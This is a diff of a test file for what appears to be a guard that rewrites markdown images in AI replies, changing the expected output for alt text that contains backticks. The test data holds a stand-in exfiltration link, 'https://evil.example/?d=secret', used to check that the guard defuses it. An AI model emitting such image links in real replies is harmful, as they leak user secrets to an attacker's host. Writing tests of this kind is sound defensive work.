@@ -70,7 +70,7 @@ describe('pictures', () => {
     [
       'its description holds code',
       `![a\`](${CDN})\`](${EVIL})`,
-      'a`\`](https://evil.example/?d=secret)',
+      'a``](https://evil.example/?d=secret)',
     ],
   ])('describes a picture when %s', (_, reply, expected) => {
     expect(guard([], [execution(CDN)]).rewrite(reply)).toBe(expected);
